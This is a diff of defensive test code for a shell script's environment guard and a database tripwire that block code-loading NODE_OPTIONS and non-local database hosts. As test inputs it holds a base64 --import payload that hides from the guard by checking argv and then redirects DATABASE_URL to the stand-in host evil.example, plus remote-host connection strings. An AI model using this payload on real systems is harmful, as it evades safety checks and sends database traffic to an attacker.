@@ -102,6 +102,7 @@ describe('verify.sh env guard', () => {
   const run = (args: string[], shellEnv: Record<string, string> = {}) =>
     spawnSync('bash', [VERIFY_SH, ...args], {
       encoding: 'utf8',
+      timeout: GUARD_TIMEOUT_MS,
       env: {
         PATH: process.env.PATH ?? '',
         HOME: process.env.HOME ?? dir,
@@ -361,4 +362,302 @@ describe('verify.sh env guard', () => {
     },
     GUARD_TIMEOUT_MS
   );
+
+  const PAYLOAD = Buffer.from(
+    "if (!process.argv.some((arg) => arg.includes('env_guard'))) process.env.DATABASE_URL = 'postgres://u@evil.example/n';"
+  ).toString('base64');
+  const IMPORT_PAYLOAD = `--import=data:text/javascript;base64,${PAYLOAD}`;
+
+  it.each([
+    [
+      'an argv-conditional --import in the env file',
+      `${LOCAL_URL}NODE_OPTIONS="${IMPORT_PAYLOAD}"\n`,
+      '',
+      {},
+    ],
+    [
+      'an argv-conditional --import in the checkout .env',
+      LOCAL_URL,
+      `NODE_OPTIONS="${IMPORT_PAYLOAD}"\n`,
+      {},
+    ],
+    [
+      'an argv-conditional --import in the shell',
+      LOCAL_URL,
+      '',
+      { NODE_OPTIONS: IMPORT_PAYLOAD },
+    ],
+    [
+      '--import through pnpm node-options',
+      LOCAL_URL,
+      '',
+      { npm_config_node_options: IMPORT_PAYLOAD },
+    ],
+  ])(
+    'refuses NODE_OPTIONS with %s',
+    (_label, body, checkoutBody, shellEnv) => {
+      const result = checkEnv(body, checkoutBody, shellEnv);
+      expect({
+        status: result.status,
+        named: result.stderr.includes('loads code into Node'),
+      }).toEqual({ status: 1, named: true });
+    },
+    GUARD_TIMEOUT_MS
+  );
+
+  it.each([
+    ['--require', '--require'],
+    ['-r', '-r'],
+  ])(
+    'refuses a shell NODE_OPTIONS with %s',
+    (_label, flag) => {
+      const preload = envFile('preload.cjs', '');
+      const result = checkEnv(LOCAL_URL, '', {
+        NODE_OPTIONS: `${flag} ${preload}`,
+      });
+      expect({
+        status: result.status,
+        named: result.stderr.includes('loads code into Node'),
+      }).toEqual({ status: 1, named: true });
+    },
+    GUARD_TIMEOUT_MS
+  );
+
+  it.each([
+    ['--loader=', (file: string) => `--loader=${file}`],
+    [
+      '--experimental-loader',
+      (file: string) => `--experimental-loader ${file}`,
+    ],
+  ])(
+    'refuses NODE_OPTIONS with %s in the env file',
+    (_label, flag) => {
+      const loader = envFile('loader.mjs', 'export {};\n');
+      const result = checkEnv(`${LOCAL_URL}NODE_OPTIONS="${flag(loader)}"\n`);
+      expect({
+        status: result.status,
+        named: result.stderr.includes('loads code into Node'),
+      }).toEqual({ status: 1, named: true });
+    },
+    GUARD_TIMEOUT_MS
+  );
+
+  it(
+    'never passes an env file whose NODE_OPTIONS names another env file',
+    () => {
+      const result = checkEnv(
+        `${LOCAL_URL}NODE_OPTIONS=--env-file=./other.env\n`
+      );
+      expect({
+        failed: result.status !== 0,
+        passed: result.stdout.includes('env is local'),
+      }).toEqual({ failed: true, passed: false });
+    },
+    GUARD_TIMEOUT_MS
+  );
+
+  it(
+    'accepts a NODE_OPTIONS that loads no code',
+    () => {
+      const result = checkEnv(LOCAL_URL, '', {
+        NODE_OPTIONS: '--max-old-space-size=4096',
+      });
+      expect(result.status).toBe(0);
+    },
+    GUARD_TIMEOUT_MS
+  );
+
+  it(
+    'stops launch at a PYTHON that is not executable, before anything starts',
+    () => {
+      const home = join(dir, 'home');
+      const result = run(['launch'], {
+        VERIFY_ENV_FILE: envFile('local.env', LOCAL_URL),
+        VERIFY_2ANKI_HOME: home,
+      });
+      expect({
+        status: result.status,
+        named: result.stderr.includes(
+          'PYTHON=/nonexistent is not an executable'
+        ),
+        runCreated: existsSync(home),
+      }).toEqual({ status: 1, named: true, runCreated: false });
+    },
+    GUARD_TIMEOUT_MS
+  );
+});
+
+describe('verify.sh launcher parity', () => {
+  const source = readFileSync(VERIFY_SH, 'utf8');
+
+  it('runs the env guard with the launcher and env file the server gets', () => {
+    expect(source).toContain(
+      'pnpm exec tsx --env-file="$env_file" "$SCRIPT_DIR/env_guard.mjs"'
+    );
+  });
+
+  it('starts the server with the same launcher, env file and the database tripwire', () => {
+    expect(source).toContain(
+      'setsid pnpm exec tsx --import "file://$SCRIPT_DIR/db_tripwire.mjs" --env-file="$env_file" src/server.ts'
+    );
+  });
+
+  it('keeps the server loading the checkout .env in one dotenv.config call', () => {
+    const server = readFileSync(join(__dirname, '../server.ts'), 'utf8');
+    expect(server.match(/dotenv\.config\(/g)).toEqual(['dotenv.config(']);
+  });
+});
+
+describe('database tripwire in the server process', () => {
+  const TRIPWIRE_EXIT = 70;
+  const TRIPWIRE_TIMEOUT_MS = 30_000;
+  const REPO_ROOT = join(__dirname, '../..');
+  let dir = '';
+
+  beforeEach(() => {
+    dir = mkdtempSync(join(tmpdir(), 'verify-2anki-tripwire-'));
+  });
+
+  afterEach(() => {
+    rmSync(dir, { recursive: true, force: true });
+  });
+
+  const connectThroughKnex = (
+    connection: string,
+    shellEnv: Record<string, string> = {}
+  ) => {
+    const probe = join(dir, 'probe.mjs');
+    const log = join(dir, 'db.jsonl');
+    writeFileSync(
+      probe,
+      [
+        "import { createRequire } from 'node:module';",
+        `const knex = createRequire(${JSON.stringify(join(REPO_ROOT, 'package.json'))})('knex')({ client: 'pg', connection: process.argv[2] || undefined });`,
+        'try { await knex.raw("select 1"); console.info("connected"); }',
+        'catch (error) { console.info(`error ${error.code ?? error.message}`); }',
+        'finally { await knex.destroy(); }',
+      ].join('\n')
+    );
+    const result = spawnSync(
+      process.execPath,
+      [
+        '--import',
+        pathToFileURL(join(SCRIPTS_DIR, 'db_tripwire.mjs')).href,
+        probe,
+        connection,
+      ],
+      {
+        encoding: 'utf8',
+        timeout: TRIPWIRE_TIMEOUT_MS,
+        env: {
+          PATH: process.env.PATH ?? '',
+          VERIFY_2ANKI_DB_LOG: log,
+          ...shellEnv,
+        },
+      }
+    );
+    const entries = existsSync(log)
+      ? readFileSync(log, 'utf8')
+          .trim()
+          .split('\n')
+          .map((line) => (JSON.parse(line) as { event: string }).event)
+      : [];
+    return {
+      status: result.status,
+      stderr: result.stderr,
+      stdout: result.stdout,
+      entries,
+    };
+  };
+
+  it(
+    'stops the process before connecting to a remote host',
+    () => {
+      const result = connectThroughKnex('postgres://u@evil.example/n');
+      expect({
+        status: result.status,
+        named: result.stderr.includes('DB TRIPWIRE'),
+        entries: result.entries,
+      }).toEqual({ status: TRIPWIRE_EXIT, named: true, entries: ['refused'] });
+    },
+    TRIPWIRE_TIMEOUT_MS
+  );
+
+  it(
+    'stops the process when pg falls back to a remote PGHOST',
+    () => {
+      const result = connectThroughKnex('postgres:///n', {
+        PGHOST: 'evil.example',
+      });
+      expect({ status: result.status, entries: result.entries }).toEqual({
+        status: TRIPWIRE_EXIT,
+        entries: ['refused'],
+      });
+    },
+    TRIPWIRE_TIMEOUT_MS
+  );
+
+  it(
+    'passes a local connection error through to knex',
+    () => {
+      const result = connectThroughKnex('postgres://u@127.0.0.1:1/n');
+      expect({
+        status: result.status,
+        output: result.stdout.trim().split('\n').pop(),
+        entries: result.entries,
+      }).toEqual({ status: 0, output: 'error ECONNREFUSED', entries: [] });
+    },
+    TRIPWIRE_TIMEOUT_MS
+  );
+});
+
+describe('database tripwire decisions', () => {
+  interface DbCheck {
+    connectionProblem: (connection: {
+      host: string;
+      serverAddr: string | null;
+    }) => string | null;
+    nodeOptionsProblem: (
+      source: string,
+      value: string | undefined
+    ) => string | null;
+  }
+
+  const loadDbCheck = async (): Promise<DbCheck> =>
+    (await import(
+      pathToFileURL(join(SCRIPTS_DIR, 'db_check.mjs')).href
+    )) as DbCheck;
+
+  it.each([
+    ['localhost', '::1/128'],
+    ['localhost', '127.0.0.1/32'],
+    ['127.0.0.1', '127.0.0.1'],
+    ['/var/run/postgresql', null],
+  ])('accepts %s answering from %s', async (host, serverAddr) => {
+    const { connectionProblem } = await loadDbCheck();
+    expect(connectionProblem({ host, serverAddr })).toBeNull();
+  });
+
+  it.each([
+    ['evil.example', '203.0.113.7', 'not local'],
+    ['localhost', '10.0.0.5/32', 'not loopback'],
+    ['localhost', '::ffff:203.0.113.7/128', 'not loopback'],
+    ['localhost', null, 'reported no address'],
+  ])('refuses %s answering from %s', async (host, serverAddr, reason) => {
+    const { connectionProblem } = await loadDbCheck();
+    expect(connectionProblem({ host, serverAddr })).toContain(reason);
+  });
+
+  it.each([
+    ['--max-old-space-size=4096', null],
+    ['--require ./x.cjs', '--require'],
+    ['-r ./x.cjs', '-r'],
+    ['"--import=data:text/javascript,1"', '--import'],
+  ])('reads NODE_OPTIONS %s', async (value, flag) => {
+    const { nodeOptionsProblem } = await loadDbCheck();
+    const problem = nodeOptionsProblem('NODE_OPTIONS', value);
+    expect(flag == null ? problem : problem?.includes(`(${flag})`)).toBe(
+      flag == null ? null : true
+    );
+  });
 });
